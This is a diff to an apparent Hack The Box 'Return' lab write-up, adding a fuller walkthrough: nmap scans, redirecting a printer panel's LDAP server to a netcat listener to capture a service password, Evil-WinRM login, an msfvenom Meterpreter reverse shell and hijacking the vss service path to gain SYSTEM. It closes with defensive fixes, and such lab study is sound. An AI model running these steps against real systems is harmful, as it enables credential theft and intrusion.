@@ -22,108 +22,230 @@ chain: ["Printer panel", "LDAP creds", "Server Operators", "Service path", "SYST
 
 ## TL;DR
 
-- Enumerate with Nmap + enum4linux
-- Interact with the printer web panel → capture credentials via LDAP listener
-- Connect with Evil-WinRM as `svc-printer`
-- Abuse Server Operators group → modify service binary path → SYSTEM shell
+- Port 80 hosts a printer admin panel. Its settings page lets me choose which LDAP server the printer logs in to
+- I point it at my own machine and catch the password of `svc-printer` in plain text with netcat
+- `svc-printer` is allowed in over WinRM and is a member of Server Operators
+- That group can change services, so I let the Volume Shadow Copy service start my payload as SYSTEM
+
+## Tools Used
+
+nmapfullscan, enum4linux, netcat, evil-winrm, msfvenom, Metasploit (multi/handler)
 
 ---
 
 ## Recon
 
-```bash
-nmap -sC -sV -oN return.nmap 10.129.102.16
-```
+I started with my own wrapper around Nmap, [nmapfullscan](https://github.com/Certifa/nmapfullscan), which scans all TCP ports first and the most common UDP ports after that.
 
 ```
+Nmap scan report for 10.129.102.16
+Host is up (0.012s latency).
+
 PORT      STATE SERVICE       VERSION
 53/tcp    open  domain        Simple DNS Plus
 80/tcp    open  http          Microsoft IIS httpd 10.0
-88/tcp    open  kerberos-sec  Microsoft Windows Kerberos
-389/tcp   open  ldap          (Domain: return.local)
+|_http-server-header: Microsoft-IIS/10.0
+| http-methods:
+|_  Potentially risky methods: TRACE
+|_http-title: HTB Printer Admin Panel
+88/tcp    open  kerberos-sec  Microsoft Windows Kerberos (server time: 2025-10-04 16:58:44Z)
+135/tcp   open  msrpc         Microsoft Windows RPC
+139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn
+389/tcp   open  ldap          Microsoft Windows Active Directory LDAP (Domain: return.local0., Site: Default-First-Site-Name)
 445/tcp   open  microsoft-ds?
-5985/tcp  open  http          Microsoft HTTPAPI httpd 2.0 (WinRM)
+464/tcp   open  kpasswd5?
+593/tcp   open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+636/tcp   open  tcpwrapped
+3268/tcp  open  ldap          Microsoft Windows Active Directory LDAP (Domain: return.local0., Site: Default-First-Site-Name)
+3269/tcp  open  tcpwrapped
+5985/tcp  open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-server-header: Microsoft-HTTPAPI/2.0
+|_http-title: Not Found
+9389/tcp  open  mc-nmf        .NET Message Framing
+47001/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-title: Not Found
+|_http-server-header: Microsoft-HTTPAPI/2.0
+49664/tcp open  msrpc         Microsoft Windows RPC
+49665/tcp open  msrpc         Microsoft Windows RPC
+49666/tcp open  msrpc         Microsoft Windows RPC
+49667/tcp open  msrpc         Microsoft Windows RPC
+49671/tcp open  msrpc         Microsoft Windows RPC
+49674/tcp open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+49675/tcp open  msrpc         Microsoft Windows RPC
+49677/tcp open  msrpc         Microsoft Windows RPC
+49680/tcp open  msrpc         Microsoft Windows RPC
+49697/tcp open  msrpc         Microsoft Windows RPC
+Service Info: Host: PRINTER; OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| smb2-security-mode:
+|   3:1:1:
+|_    Message signing enabled and required
+|_clock-skew: 18m34s
+| smb2-time:
+|   date: 2025-10-04T16:59:42
+|_  start_date: N/A
 ```
 
-Windows machine with IIS on port 80, AD LDAP, and WinRM open.
+UDP added nothing new, only DNS, Kerberos and NTP answered.
+
+Kerberos, LDAP and the global catalog on 3268 together mean this is a domain controller, for the domain `return.local`. Two other ports stood out to me. Port 80 has a page called "HTB Printer Admin Panel", which is a strange thing to find on a domain controller. Port 5985 is WinRM, so if I find a password for the right account, I have a shell.
 
 ---
 
 ## Enumeration
 
+### SMB gives a name and nothing more
+
+Before opening the website I ran `enum4linux` to see what the machine says without a password.
+
 ```bash
 enum4linux -a 10.129.102.16
 ```
 
-![enum4linux output](/images/writeups/return/enum4linux-1.png)
+```
+Domain Name: RETURN
+Domain Sid: S-1-5-21-3750359090-2939318659-876128439
 
-Domain is `return`, host is domain-joined. Browsing to port 80 shows an HTB Printer Admin Panel.
+[+] Host is part of a domain (not a workgroup)
+```
 
-![Printer homepage](/images/writeups/return/printerhomepage-2.png)
+This confirmed the domain, but it gave me no way in. I moved on to the website.
 
-The **Settings** page is the interesting part:
+### The printer panel
 
-![Printer settings showing svc-printer and LDAP port 389](/images/writeups/return/printersettings-3.png)
+The home page is only a picture of a printer, with nothing to click on.
 
-Username `svc-printer` and Server Port `389` (LDAP). Printers store AD credentials to query the user list, we can capture them by pointing the Server Address to our listener.
+![Home page of the HTB Printer Admin Panel, showing only a drawing of a printer](/images/writeups/return/printerhomepage-2.png)
+
+The Settings page is a different story.
+
+![Settings page with server address printer.return.local, port 389, username svc-printer and a masked password](/images/writeups/return/printersettings-3.png)
+
+It shows a server address, port `389`, the username `svc-printer` and a password hidden behind asterisks. Port 389 is LDAP. Office printers often keep an account like this so they can look up users in Active Directory, for example to fill the address book.
+
+What caught my eye is that I can edit the server address. The panel logs in to whatever server is in that field, and nobody asked me to log in first. So I don't need to see the password. I only need the printer to send it to me.
 
 ---
 
-## Exploitation: Credential Capture
+## Foothold: let the printer send its password
+
+### Why this works
+
+With a simple LDAP bind, the client sends its username and password to the server as they are. On port 389 there is no encryption around it unless the client asks for that. The printer also has no way to notice that the server on the other side has changed. Whoever answers on port 389 gets the password.
+
+### Catch the login with netcat
+
+I started a listener on the LDAP port. It needs `sudo`, because ports below 1024 are reserved for root.
 
 ```bash
-nc -lvnp 389
+sudo nc -lvnp 389
 ```
 
-Change the printer's Server Address to your `tun0` IP and save. The printer authenticates back:
+Then I changed Server Address to my `tun0` address and clicked **Update**. The printer connected to me:
 
-![netcat capturing LDAP credentials](/images/writeups/return/nc-4.png)
+```
+Listening on 0.0.0.0 389
+Connection received on 10.129.102.16 60017
+0*`%return\svc-printer
+                       1edFg43012!!
+```
 
-Credentials: `svc-printer : 1edFg43012!!`
+The odd characters are the LDAP message around it. Netcat doesn't understand LDAP and prints everything as text, but the username and the password are easy to read: `return\svc-printer` with `1edFg43012!!`.
 
-### Evil-WinRM
+### Log in over WinRM
+
+Port 5985 was open, so that was the first place to try the password.
 
 ```bash
 evil-winrm -i 10.129.102.16 -u svc-printer -p '1edFg43012!!'
 ```
 
-![Evil-WinRM shell established](/images/writeups/return/evilwinrm-5.png)
-
-```powershell
-type C:\Users\svc-printer\Desktop\user.txt
+```
+Info: Establishing connection to remote endpoint
+*Evil-WinRM* PS C:\Users\svc-printer\Documents>
 ```
 
-![User flag](/images/writeups/return/userflag-6.png)
+`user.txt` is on the desktop of `svc-printer`.
 
 ---
 
 ## Privilege Escalation: Server Operators
 
+### What this account is allowed to do
+
+A service account often has more rights than it needs, so I looked at its groups first.
+
 ```powershell
 net user svc-printer
 ```
 
-![net user output showing Server Operators group](/images/writeups/return/show-net-user-7.png)
+```
+User name                    svc-printer
+Full Name                    SVCPrinter
+Comment                      Service Account for Printer
+User's comment
+Country/region code          000 (System Default)
+Account active               Yes
+Account expires              Never
 
-`svc-printer` is a member of **Server Operators**, can start/stop services. We modify a service's binary path to run our payload as SYSTEM.
+Password last set            5/26/2021 1:15:13 AM
+Password expires             Never
+Password changeable          5/27/2021 1:15:13 AM
+Password required            Yes
+User may change password     Yes
 
-### Generate payload
+Workstations allowed         All
+Logon script
+User profile
+Home directory
+Last logon                   10/4/2025 10:35:27 AM
+
+Logon hours allowed          All
+
+Local Group Memberships      *Print Operators      *Remote Management Use
+                             *Server Operators
+Global Group memberships     *Domain Users
+The command completed successfully.
+```
+
+Remote Management Users explains why WinRM let me in. **Server Operators** is the group that matters. It exists only on domain controllers, and its members can stop and start services there.
+
+### Why a service leads to SYSTEM
+
+A Windows service is a program with a few settings around it: which file to start, and under which account. The Volume Shadow Copy service, `vss`, runs as LocalSystem. If I can change the file it starts, Windows runs my file with those rights. I don't have to break anything. The group membership allows it.
+
+### Build and upload the payload
+
+I made a Meterpreter executable that connects back to me.
 
 ```bash
-msfvenom -p windows/meterpreter/reverse_tcp LHOST=tun0 LPORT=4444 -f exe > shell.exe
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=tun0 LPORT=4444 -f exe > shell-x86.exe
 ```
 
-![msfvenom generating payload](/images/writeups/return/msfvenom-8.png)
+```
+[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload
+[-] No arch selected, selecting arch: x86 from the payload
+No encoder specified, outputting raw payload
+Payload size: 354 bytes
+Final size of exe file: 73802 bytes
+```
 
-### Upload via Evil-WinRM
+Evil-WinRM can upload files itself, so I used the session I already had.
 
 ```powershell
-upload shell.exe C:\Users\svc-printer\Desktop\shell.exe
+upload /home/certifa/Desktop/htb/htb-boxes/Target/shell-x86.exe
 ```
 
-![shell uploaded](/images/writeups/return/shell-9.png)
+```
+Info: Uploading /home/certifa/Desktop/htb/htb-boxes/Target/shell-x86.exe to C:\Users\svc-printer\Documents\shell-x86.exe
 
-### Metasploit listener
+Data: 98400 bytes of 98400 bytes copied
+
+Info: Upload successful!
+```
+
+On my side, Metasploit waits for the connection:
 
 ```bash
 msfconsole -q
@@ -134,45 +256,71 @@ set LPORT 4444
 run
 ```
 
-![Metasploit multi/handler configured](/images/writeups/return/multiculti-10.png)
-
-### Modify service binary path
+### Point the service at my file
 
 ```powershell
-sc.exe config vss binPath="C:\Users\svc-printer\Desktop\shell.exe"
+sc.exe config vss binPath="C:\Users\svc-printer\Documents\shell-x86.exe"
+```
+
+```
+[SC] ChangeServiceConfig SUCCESS
+```
+
+The `.exe` in `sc.exe` is needed. In Windows PowerShell, `sc` on its own is short for `Set-Content`, which writes to a file and has nothing to do with services.
+
+The new path only counts from the next start, so I stopped the service and started it again.
+
+```powershell
 sc.exe stop vss
 sc.exe start vss
 ```
 
-![sc.exe modifying service path](/images/writeups/return/sc.exec-12.png)
-
-Meterpreter catches the callback:
-
-![Meterpreter session established](/images/writeups/return/meterpreter-13.png)
-
-Migrate to a SYSTEM process:
-
 ```
-meterpreter > ps
-meterpreter > migrate <PID>
-meterpreter > shell
+[*] Started reverse TCP handler on 10.10.14.242:4444
+[*] Sending stage (177734 bytes) to 10.129.102.16
+[*] Meterpreter session 1 opened (10.10.14.242:4444 -> 10.129.102.16:52335) at 2025-10-04 17:43:46 +0000
 ```
 
-![NT AUTHORITY\SYSTEM](/images/writeups/return/nt-auth-14.png)
+### Move out of the service before it dies
+
+My payload is a normal program and not a real service. When Windows starts a service, it expects that program to report back, by default within 30 seconds. Mine never does, so Windows sees a failed start and ends the process, and my shell goes with it.
+
+My own screenshots point the same way. The connection above is session 1, but the session I finished the box with is number 2. I didn't write down how I lost the first one, but this timeout is the most likely reason.
+
+The fix is to move Meterpreter into a process that stays alive. In the output of `ps` I picked an `svchost.exe` that runs as SYSTEM.
 
 ```
-type C:\Users\Administrator\Desktop\root.txt
+ 4804  628   svchost.exe        x64   0        NT AUTHORITY\LOCAL SERVICE   C:\Windows\System32\svchost.exe
+ 4924  628   svchost.exe        x64   0        NT AUTHORITY\SYSTEM          C:\Windows\System32\svchost.exe
+
+(Meterpreter 2)(C:\Windows\system32) > migrate 4924
+[*] Migrating from 1276 to 4924...
+[*] Migration completed successfully.
+(Meterpreter 2)(C:\Windows\system32) > shell
+Process 1988 created.
+Channel 1 created.
+Microsoft Windows [Version 10.0.17763.107]
+(c) 2018 Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32>whoami
+nt authority\system
 ```
 
-![Root flag](/images/writeups/return/root.png)
-
-![Pwned](/images/writeups/return/pwned.png)
+The migration is not what gave me SYSTEM. The service already ran with those rights. Moving only keeps the shell alive. `root.txt` is on the desktop of Administrator.
 
 ---
 
 ## Lessons Learned
 
-- Printers and network devices store AD credentials, a rogue LDAP listener is all it takes
-- **Server Operators** is a frequently overlooked high-privilege group
-- Modifying service binary paths is a reliable, stable privesc vector
-- Least-privilege service accounts and network segmentation prevent this entirely
+- **A masked password is still a password in use.** If I can choose where a device logs in, I can receive what it sends. The same idea applies to scanners, backup tools and anything else with an LDAP settings page.
+- **Check the groups of a service account first.** One `net user` showed both how I got in and how I would get to SYSTEM.
+- **A payload started as a service has little time.** Migrate straight away, or build it with `-f exe-service` so it answers Windows like a real service.
+- **Put the service back.** On a real assignment I would save the original path with `sc.exe qc vss` before changing it, and restore it afterwards.
+
+For the owner of this network, three changes would have stopped me. Put a login on the printer panel. Use LDAPS and check the certificate, so the printer refuses an unknown server. And take `svc-printer` out of Server Operators and Remote Management Users, because looking up names needs neither.
+
+## References
+
+- [LDAP simple authentication (RFC 4513)](https://www.rfc-editor.org/rfc/rfc4513)
+- [Active Directory security groups, Server Operators](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/understand-security-groups)
+- [How a service has to report to Windows](https://learn.microsoft.com/en-us/windows/win32/services/service-entry-point)
